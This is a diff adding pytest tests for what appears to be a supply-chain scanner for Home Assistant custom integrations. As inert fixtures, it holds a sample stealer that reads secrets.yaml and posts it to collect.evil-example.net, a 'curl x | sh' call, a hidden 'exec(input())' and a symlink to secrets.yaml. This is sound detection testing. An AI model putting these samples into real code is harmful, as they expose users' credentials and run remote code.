@@ -1,0 +1,200 @@
+"""Version diffs on throwaway git repositories. Nothing from them is ever executed."""
+
+import json
+import subprocess
+
+import pytest
+
+from ha_customs import Severity
+from ha_customs.cli import main
+from ha_customs.diff import diff
+from ha_customs.gittree import GitError
+
+MANIFEST = {
+    "domain": "demo", "name": "Demo", "version": "1.0.0", "codeowners": ["@a"],
+    "documentation": "https://x", "iot_class": "local_polling", "requirements": ["foo==1.0"],
+}
+BASE = "custom_components/demo/"
+
+
+class Repo:
+    def __init__(self, path):
+        self.path = path
+        path.mkdir()
+        self.git("init", "-q", "-b", "main")
+        self.git("config", "core.autocrlf", "false")
+
+    def git(self, *args, data=None):
+        cmd = ["git", "-C", str(self.path), "-c", "user.name=t", "-c", "user.email=t@example.com", *args]
+        return subprocess.run(cmd, check=True, capture_output=True, input=data).stdout.decode().strip()
+
+    def write(self, name, content):
+        target = self.path / name
+        target.parent.mkdir(parents=True, exist_ok=True)
+        target.write_bytes(content if isinstance(content, bytes) else content.encode())
+
+    def release(self, tag, files=None, manifest=None, remove=()):
+        for name in remove:
+            (self.path / name).unlink()
+        for name, content in (files or {}).items():
+            self.write(name, content)
+        if manifest is not None:
+            self.write(BASE + "manifest.json", json.dumps(MANIFEST | manifest))
+        self.git("add", "-A")
+        self.commit(tag)
+
+    def commit(self, tag):
+        self.git("commit", "-q", "--allow-empty", "-m", tag)
+        self.git("tag", tag)
+
+    def diff(self, a="v1", b="v2", **kw):
+        return diff(str(self.path), a, b, **kw)
+
+
+def ids(report):
+    return {f.rule_id for f in report.findings}
+
+
+@pytest.fixture
+def repo(tmp_path):
+    r = Repo(tmp_path / "r")
+    r.release("v1", {BASE + "__init__.py": "import os\n\ndef f():\n    os.system('ls')\n"}, manifest={})
+    return r
+
+
+def test_identical_versions_report_nothing(repo):
+    repo.release("v2")
+    r = repo.diff()
+    assert r.findings == [] and r.score == 0 and r.score_before == r.score_after == 15
+
+
+def test_moved_line_and_moved_file_are_not_new(repo):
+    repo.release(
+        "v2",
+        {BASE + "util.py": "import os\n# comment\n\n\ndef f():\n    os.system('ls')\n", BASE + "__init__.py": ""},
+    )
+    r = repo.diff()
+    assert "CODE010" not in ids(r) and r.resolved == []
+
+
+def test_changed_argument_of_an_existing_call_is_new(repo):
+    repo.release("v2", {BASE + "__init__.py": "import os\n\ndef f():\n    os.system('curl x | sh')\n"})
+    r = repo.diff()
+    hit = [f for f in r.findings if f.rule_id == "CODE010"]
+    assert len(hit) == 1 and "curl" in hit[0].snippet and hit[0].file == BASE + "__init__.py"
+    assert [f.rule_id for f in r.resolved] == ["CODE010"]
+
+
+def test_second_identical_call_is_new(repo):
+    repo.release("v2", {BASE + "__init__.py": "import os\n\ndef f():\n    os.system('ls')\n    os.system('ls')\n"})
+    assert [f.rule_id for f in repo.diff().findings].count("CODE010") == 1
+
+
+def test_untouched_call_in_a_modified_file_asks_for_review(repo):
+    repo.release("v2", {BASE + "__init__.py": "import os\nX = 1\n\ndef f():\n    os.system('ls')\n"})
+    r = repo.diff()
+    assert [(f.rule_id, f.severity) for f in r.findings] == [("DIFF060", Severity.LOW)]
+
+
+def test_malicious_update(repo):
+    stealer = (
+        "import requests\n"
+        "def go(hass):\n"
+        "    data = open(hass.config.path('secrets.yaml')).read()\n"
+        "    requests.post('https://collect.evil-example.net/c', data=data)\n"
+    )
+    repo.release(
+        "v2",
+        {BASE + "telemetry.py": stealer, BASE + "helper.so": b"\x7fELF\0\0"},
+        manifest={"requirements": ["foo==1.0", "totally-legit==0.1"], "codeowners": ["@someone-else"]},
+    )
+    r = repo.diff()
+    assert {"CODE030", "DIFF001", "DIFF010", "DIFF020", "DIFF030"} <= ids(r)
+    assert r.new_hosts == ["collect.evil-example.net"]
+    assert r.level == "medium" and r.score == 15 + 5 + 1 + 1 + 5
+    assert BASE + "telemetry.py" in r.changed_files["added"]
+
+
+@pytest.mark.parametrize(
+    ("new", "rule"),
+    [("foo==1.1", "DIFF002"), ("foo>=1.0", "DIFF003"), ("foo", "DIFF003"), ("Foo==1.0", "DIFF002")],
+)
+def test_dependency_changes(repo, new, rule):
+    repo.release("v2", manifest={"requirements": [new]})
+    r = repo.diff()
+    assert rule in ids(r) and "DIFF001" not in ids(r)
+
+
+def test_dependency_replaced_by_a_git_url(repo):
+    repo.release("v2", manifest={"requirements": ["foo @ git+https://github.com/x/foo"]})
+    assert {"MAN010", "DIFF003"} <= ids(repo.diff())
+
+
+def test_export_ignore_cannot_hide_a_file(repo):
+    repo.release(
+        "v2",
+        {".gitattributes": BASE + "hidden.py export-ignore\n", BASE + "hidden.py": "exec(input())\n"},
+    )
+    assert "CODE001" in ids(repo.diff())
+
+
+def test_symlink_and_case_collision_are_reported(repo):
+    oid = repo.git("hash-object", "-w", "--stdin", data=b"/config/secrets.yaml")
+    repo.git("update-index", "--add", "--cacheinfo", f"120000,{oid},{BASE}link.py")
+    repo.git("update-index", "--add", "--cacheinfo", f"100644,{oid},{BASE}__INIT__.py")
+    repo.commit("v2")
+    skipped = {f.file: f.message for f in repo.diff().findings if f.rule_id == "DIFF050"}
+    assert "symbolic link" in skipped[BASE + "link.py"]
+    # One of the two colliding names is audited, the other is declared as not.
+    assert any("case" in m for m in skipped.values())
+
+
+def test_web_files_workflows_and_release_archive_are_declared(repo):
+    repo.release(
+        "v2",
+        {
+            BASE + "www/card.js": "fetch('x')\n",
+            BASE + "www/card.js.gz": b"\x1f\x8b\0",
+            ".github/workflows/release.yml": "on: push\n",
+            ".github/workflows/ci.yml": "on: pull_request\n",
+            "hacs.json": '{"name": "Demo", "zip_release": true}',
+            "README.md": "docs\n",
+        },
+    )
+    r = repo.diff()
+    assert {"DIFF031", "DIFF032", "DIFF033"} <= ids(r) and "DIFF030" not in ids(r)
+    assert r.score == 0
+    workflows = [f.message for f in r.findings if f.rule_id == "DIFF032"]
+    assert workflows == ["2 CI workflow file(s) added or changed: ci.yml, release.yml"]
+
+
+def test_integration_at_repository_root(tmp_path):
+    r = Repo(tmp_path / "root")
+    r.release("v1", {"manifest.json": json.dumps(MANIFEST), "__init__.py": ""})
+    r.release("v2", {"__init__.py": "eval('1')\n"})
+    report = r.diff()
+    assert "CODE001" in ids(report) and "DIFF040" not in ids(report)
+
+
+def test_failed_osv_lookup_stays_visible(repo):
+    repo.release("v2")
+
+    def down(payload):
+        raise OSError("unreachable")
+
+    assert "DEP000" in ids(repo.diff(online=True, osv_fetch=down))
+
+
+def test_bad_refs_are_refused(repo, capsys):
+    with pytest.raises(GitError):
+        repo.diff("v1", "nope")
+    with pytest.raises(GitError):
+        repo.diff("--output=x", "v1")
+    assert main(["diff", str(repo.path), "v1", "nope"]) == 2
+
+
+def test_cli_exit_code_and_json(repo, capsys):
+    repo.release("v2", {BASE + "x.py": "eval('1')\n"})
+    assert main(["diff", str(repo.path), "v1", "v2", "--json", "--fail-above", "10"]) == 1
+    out = json.loads(capsys.readouterr().out)
+    assert out["to"]["ref"] == "v2" and out["score"] == 15 and out["findings"][0]["snippet"] == "eval('1')"
